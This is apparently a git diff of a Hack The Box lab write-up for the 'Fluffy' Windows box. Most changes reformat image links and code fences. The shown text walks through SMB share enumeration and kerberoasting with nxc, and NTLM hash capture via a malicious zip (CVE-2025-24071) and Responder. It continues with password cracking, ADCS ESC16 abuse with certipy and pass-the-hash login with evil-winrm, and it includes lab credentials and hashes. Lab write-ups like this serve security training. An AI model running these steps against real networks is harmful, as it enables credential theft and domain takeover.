@@ -1,7 +1,10 @@
 As is common in real life Windows pentests, you will start the Fluffy box with credentials for the following account: j.fleischman / J0elTHEM4n1990!
 
 IP: 10.129.232.88
+
 nmap:
+
+```
 Starting Nmap 7.991 ( https://nmap.org ) at 2026-12-03 15:42 -0500
 Nmap scan report for 10.129.232.88
 Host is up, received echo-reply ttl 127 (0.017s latency).
@@ -53,7 +56,7 @@ Host script results:
 
 Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
 Nmap done: 1 IP address (1 host up) scanned in 72.40 seconds
-
+```
 
 
 
@@ -62,7 +65,7 @@ since this box is a assumed breach, we see smb on 445 so we try to enumerated wi
 nxc smb 10.129.232.88 -u 'j.fleischman' -p 'J0elTHEM4n1990!'
 ```
 
-![[Pasted image 20261203154621.png]]
+![](<images/Pasted image 20261203154621.png>)
 
 perfect we see that they are valid creds enumerate the shares
 
@@ -70,12 +73,12 @@ perfect we see that they are valid creds enumerate the shares
 nxc smb 10.129.232.88 -u 'j.fleischman' -p 'J0elTHEM4n1990!' --shares
 ```
 
-![[Screenshot 2026-12-03 154800.png]]
+![](<images/Screenshot 2026-12-03 154800.png>)
 
 
 interesting the IT share has quite a lot 
 
-![[Pasted image 20261203155432.png]]
+![](<images/Pasted image 20261203155432.png>)
 
 
 we also run some kerberoasting on the box using the creds that we got
@@ -84,7 +87,7 @@ we also run some kerberoasting on the box using the creds that we got
 nxc ldap 10.129.232.88 -u j.fleischman -p 'J0elTHEM4n1990!' --kerberoasting output.txt
 ```
 
-![[Pasted image 20261203162800.png]]
+![](<images/Pasted image 20261203162800.png>)
 
 in parallel we can also run rusthound to create a ingest of the AD and examine it on bloodhound
 
@@ -96,7 +99,7 @@ rusthound-ce --domain fluffy.htb -u j.fleischman -p 'J0elTHEM4n1990!' --zip
 
 in the PDF we notice a list of CVEs that might interest us 
 
-![[Pasted image 20261203155724.png]]
+![](<images/Pasted image 20261203155724.png>)
 
 
 our target here is CVE-2025-24071, we come to this conclusion, after reading how the exploit works we need a write perms to a smb share to extract NTLM hashes, looking back at our smb enumeration, we have write access over the IT share and we can attempt to exploit it
@@ -105,16 +108,16 @@ using the following poc: https://github.com/BardLaudian/CVE-2025-24071
 
 we create a malicious report.zip and we upload to the IT file share, it then gets unzipped and hits our responder with the NTLM hash of the user that unzipped our malicious file, in this case p.agila
 
-![[Pasted image 20261204144007.png]]
+![](<images/Pasted image 20261204144007.png>)
 
 
 with the hash we can proceed to crack it using hashcat and we get p.agila's password
 
-![[Pasted image 20261204145338.png]]
+![](<images/Pasted image 20261204145338.png>)
 
 we can check bloodhound and see p.agila is a member off
 
-![[Pasted image 20261204145639.png]]
+![](<images/Pasted image 20261204145639.png>)
 
 
 what instantly pops out for me we can see that they are apart of service account manager and we can possibly leverage that extract the hashes for the winrm or the ca service account. before we do that we need to add p.agila to the service accounts group, after that we are able to change the password for the service accounts and compromise them.
@@ -210,7 +213,7 @@ to exploit esc16 we have to do the following:
 certipy-ad account -u p.agila -p prometheusx-303 -dc-ip 10.129.232.88 -user ca_svc -upn administrator update 
 ```
 
-![[Pasted image 20261204155519.png]]
+![](<images/Pasted image 20261204155519.png>)
 
 2) with the upn now being administrator we can request the CA a certificate tied to our upn which is now administrator
 
@@ -218,7 +221,7 @@ certipy-ad account -u p.agila -p prometheusx-303 -dc-ip 10.129.232.88 -user ca_s
 certipy-ad req -u ca_svc -hashes ca0f4f9e9eb8a092addf53bb03fc98c8 -ca FLUFFY-DC01-CA -template User -upn administrator -dc-ip 10.129.232.88
 ```
 
-![[Pasted image 20261204155555.png]]
+![](<images/Pasted image 20261204155555.png>)
 
 3) with the administrator.pfx we can attempt to get the admin hash but its going to fail
 
@@ -226,7 +229,7 @@ certipy-ad req -u ca_svc -hashes ca0f4f9e9eb8a092addf53bb03fc98c8 -ca FLUFFY-DC0
 certipy-ad auth -dc-ip 10.129.232.88 -pfx administrator.pfx -username administrator -domain fluffy.htb
 ```
 
-![[Pasted image 20261204155628.png]]
+![](<images/Pasted image 20261204155628.png>)
 
 this fails because I believe the CA is trying to match the username to the upn but because its a mismatch it doesn't give us the admin hash.
 
@@ -235,7 +238,7 @@ this fails because I believe the CA is trying to match the username to the upn b
 certipy-ad account -u p.agila -p prometheusx-303 -dc-ip 10.129.232.88 -user ca_svc -upn ca_svc update
 ```
 
-![[Pasted image 20261204160208.png]]
+![](<images/Pasted image 20261204160208.png>)
 
 
 
@@ -244,7 +247,7 @@ certipy-ad auth -dc-ip 10.129.232.88 -pfx administrator.pfx -username administra
 ```
 
 
-![[Pasted image 20261204160242.png]]
+![](<images/Pasted image 20261204160242.png>)
 
 
 with the admin hash we can now evil-winrm into the box as admin and grab the root flag
@@ -253,6 +256,6 @@ with the admin hash we can now evil-winrm into the box as admin and grab the roo
 evil-winrm -i 10.129.232.88 -u administrator -H 8da83a3fa618b6e3a00e93f676c92a6e
 ```
 
-![[Pasted image 20261204160432.png]]
+![](<images/Pasted image 20261204160432.png>)
 
 
